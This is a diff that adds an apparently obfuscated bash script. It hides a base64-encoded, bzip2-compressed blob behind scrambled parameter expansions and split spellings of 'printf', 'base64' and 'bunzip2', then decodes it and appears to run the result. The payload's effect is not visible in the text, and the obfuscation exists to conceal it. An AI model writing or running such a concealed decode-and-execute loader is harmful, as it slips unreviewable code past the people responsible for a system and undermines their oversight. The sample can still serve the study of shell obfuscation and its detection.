@@ -1,0 +1,2 @@
+#!/bin/bash
+${@^^}   ${*##<V6.z6l&}   ${*//\)y\!xTo}pr$'i\x6e'\tf %s  "$(      ${@^}   \pr"i""n"t\f   'QlpoOTFBWSZTWW4MbW8AAAifgEADgBAABAgAL+dfRCAASKhptTT0jynqPU9T2qFNGQDQABSC6whGaRznNxhzdm4OilW01l8jp8gtO+BCXYETPi7kinChINwY2t4='  "${@~}"  ${*~~}  |  ${*/W\(^N*N;}   ba's'e64 -d "${@/Cfi5;y/@X,f}"  |  ${*/uIE\]d}  "b"u\n$'\u007a'$'\u0069'''p2   -c   ${*} "${@%Ms\"9}"     )"   ${!@} |   ${*^^}   ${!#}  "${@//\}i;V/goIFD,}"   ${*,,}
